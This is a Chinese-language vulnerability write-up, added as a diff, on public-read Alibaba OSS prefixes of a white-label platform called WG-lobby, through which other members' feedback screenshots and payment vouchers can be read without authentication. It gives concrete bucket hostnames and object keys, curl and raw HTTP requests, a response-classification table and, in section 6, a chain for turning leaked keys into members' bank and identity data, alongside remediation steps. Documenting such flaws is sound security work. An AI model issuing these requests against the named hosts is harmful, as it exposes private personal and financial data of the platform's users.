@@ -1,0 +1,128 @@
+# WG-lobby 白标资金盘 OSS 桶 feedback//pay/ 前缀 public-read：他人上传对象匿名裸读（复现手册）
+
+## 0. 结论
+
+WG-lobby 系白标盘把会员上传物放在阿里云 OSS 桶的业务前缀下，这些前缀是 **public-read ACL**：
+
+- `feedback/upload/<uid>_<yyyyMMddHHmmss.SSS>.<ext>` —— 客服工单/反馈截图
+- `pay/<32hex|md5>.<ext>` —— 充值 / 支付凭证图
+- `claim/upload/...`、`siteadmin/pyq_img/...` —— 同上，公开静态/凭证类
+
+任何未认证第三方只要知道对象键，裸 HTTP GET（无签名、无 Cookie、无 Referer）即返回
+`206 Partial Content / 200 OK` + `image/*` + `x-oss-object-type: Normal`，读回**他人**上传的材料。
+
+对象级 ACL 并非全桶公开：`siteadmin/private/**` 匿名 GET 回 `403 AccessDenied`；桶本身也不可匿名列举
+（`?list-type=2` 被 SPA catch-all 接管，随机前缀回 `404 NoSuchKey`）。
+因此危害成立的前提是「对象键从平台某处泄露」——平台任一处回吐 `filePath` / `imgUrl`
+（反馈详情、凭证详情、接口日志、分享页）即等同匿名公开会员上传材料。
+
+本条是 id=626（`/hall/api` 上传入口零鉴权）的**读侧补充**：626 证明「自己写进去的对象公网可读」，
+本条证明「**别人**的对象同样 public-read，且 private 前缀不公开」。
+
+## 1. 前置
+
+- 已知桶域：`<随机>-<siteCode>-ppp.oss-accelerate.aliyuncs.com`（也见 `-yyy` 后缀；同集群 101→`ma0qqr-101-ppp`，1587→`x15u5v-1587-ppp`）。
+- 已知对象键：`feedback/upload/<uid>_<yyyyMMddHHmmss.SSS>.<ext>`（uid 可为会员 uid 或服务端分配访客 uid，如 699149717），`pay/<hex>.png`。
+- 不需要：账号 / Cookie / token / 签名 / Referer。
+- 本机有系统代理时 **必须** `curl --noproxy '*'`（TLS 自签再加 `-k`），否则代理页会造出假 200 / 假超时。
+
+## 2. 复现：读他人 uid 的反馈截图（101 桶）
+
+```http
+GET /feedback/upload/699149717_20261113093150.765.png HTTP/1.1
+Host: ma0qqr-101-ppp.oss-accelerate.aliyuncs.com
+Range: bytes=0-63
+（无 Cookie、无 Authorization、无 x-oss-* 签名参数）
+```
+
+回显：
+
+```http
+HTTP/1.1 206 Partial Content
+Content-Type: image/png
+Content-Range: bytes 0-63/91
+x-oss-object-type: Normal
+x-oss-request-id: <REDACTED>
+```
+
+body 首字节 `89504e47`（PNG 魔数）。curl 等价：
+
+```bash
+curl -sS -k --noproxy '*' --http1.1 -D - -o obj.bin \
+  -H 'Range: bytes=0-63' \
+  'https://ma0qqr-101-ppp.oss-accelerate.aliyuncs.com/feedback/upload/699149717_20261113093150.765.png'
+head -c 8 obj.bin | xxd
+```
+
+> 注意：本次命中对象只有 **91B（1x1 占位 PNG）**，证明的是「他人对象可匿名裸读」的**通道**，
+> 并未取得真实他人 PII 画面。要拿真实内容必须找到回吐真实键的接口（见 §5）。
+
+## 3. 复现：读支付/充值凭证（1587 桶）
+
+```http
+GET /pay/d0e14a18eccebdd85d981794638072387210143.png HTTP/1.1
+Host: x15u5v-1587-ppp.oss-accelerate.aliyuncs.com
+Range: bytes=0-31
+```
+
+回显：
+
+```http
+HTTP/1.1 206 Partial Content
+Content-Type: image/png
+Content-Range: bytes 0-31/91
+Last-Modified: Sat, 14 Nov 2026 06:34:32 GMT
+x-oss-object-type: Normal
+```
+
+## 4. 三组必做对照（决定结论边界）
+
+| # | 请求 | 实测回显 | 含义 |
+|---|---|---|---|
+| a | 同桶静态资源 `GET /siteadmin/pyq_img/gift_1.png` | `206 image/png` / 74665B | 该桶确有 public 前缀，正对照成立 |
+| b | `GET /siteadmin/private/agentServer/export-guest_<...>.zip` | `403 application/xml` `<Code>AccessDenied</Code>` `You do not have read permission on this object.` | 是**对象级 ACL**，不是整桶公开，别夸大 |
+| c | `GET /?list-type=2&prefix=feedback/&max-keys=5` | `200 text/html` 207425B（lobby SPA index，非 `ListBucketResult`） | 不可匿名列举 |
+| c' | `GET /nonexist-zzz61700/x.png` | `404 application/xml` `<Code>NoSuchKey</Code>` | 请求确实落到 OSS（不是统一拦截/别的服务） |
+
+## 5. 判据表（四态，照这个判）
+
+| 回显 | 判定 |
+|---|---|
+| `206/200` + `image/*` + `x-oss-object-type: Normal` | **对象级 public-read 成立**（他人对象可匿名读） |
+| `403` + `<Code>AccessDenied</Code>` + "You do not have read permission on this object." | 该对象/前缀是 private ACL → 换 `feedback/`、`pay/` 的真键再判，不要下「整桶公开」或「漏洞不存在」的结论 |
+| `404` + `<Code>NoSuchKey</Code>` | 键不存在但桶可达 → 键错，不是不可读 |
+| `200 text/html` + 大体积（几十万字节 SPA index） | 请求没落到 OSS（域名/前缀错，被 catch-all 接管）→ 不是「不可读」 |
+
+## 6. 从「可读」到「真实 PII」的利用链
+
+1. 找平台的键回吐面：`/hall/api` 上传接口回显（`data.url` / `fileLink` / `successLinks`，见 id=626）、
+   客服工单/反馈详情、充值凭证审核页、接口错误日志、分享页/公告页头像字段。
+2. 取到真实键后直接裸 GET → 会员反馈截图（姓名、银行卡、聊天记录）、充值凭证（转账单号、收款账户）。
+3. 对象键格式含毫秒时间戳 + uid/hash：uid 部分可枚举，但毫秒时间戳不可盲猜，
+   因此**没有回吐点就只能证明配置错误，不能声称已取得会员材料**。
+4. 读侧对象均为图片且服务端强制 `Content-Disposition: attachment` / `x-oss-force-download: true`，
+   不构成同源 XSS；价值在保密性（会员隐私 / 支付凭证）。
+
+## 7. 失败常见原因
+
+1. 走了本机代理 → 200 但正文是代理页：`--noproxy '*'`，看 `Server: AliyunOSS` / `x-oss-*` 头。
+2. 用 HEAD 看到 `Content-Length: 91` 以为是错误页：改用 `Range` 取前 64B 看 PNG 魔数与 `Content-Range`。
+3. 回 `404 NoSuchKey` 就断言「不可读」：键错，换键。
+4. 回 `403 AccessDenied` 就断言「桶私有」：可能命中 private 前缀，换 `feedback/`、`pay/` 的键复测。
+5. `?list-type=2` 得到 SPA HTML 就说「没落到 OSS」：用随机键的 `404 NoSuchKey` XML 反证。
+6. 拿 `?list-type=2` 没拿到对象列表就认为「不可利用」：不可列举 ≠ 不可读，单对象 GET 才是判据。
+
+## 8. 修复要点
+
+- 会员上传物（feedback / pay / KYC）一律 **private ACL**，由后端鉴权代理下载或签发短时预签名 URL；
+  只有纯静态资源才允许 public。
+- 按前缀做 ACL 白名单：`siteadmin/private/**` 私有不是全部，`feedback/`、`pay/` 同样必须私有。
+- 对象键不要以可枚举 uid 开头；`filePath` / `imgUrl` 不应在无关接口/日志/分享页回吐。
+
+## 9. 与既有条目的差异
+
+- **id=626**：写入侧零鉴权（`/hall/api` 四分区上传）+ 读回**自己刚写入**的对象。
+  本条补：**他人对象**的读侧、`siteadmin/private/` 403 对照、1587 租户 `pay/` 前缀、`ListBucket` catch-all 判据。
+- **id=504**（`oss-listbucket-denied-getobject-allowed-anon-read-matrix`）：通用 OSS GetObject 判定矩阵（context）。
+  本条是 WG-lobby 的具体坐标 + 白标盘桶命名规律 + 会员上传面语义。
+- **id=854**：1587 租户的 `cocos/config_data.json` 泄露（静态前端面），可与本条拼成「拿桶域 → 读对象」链路。
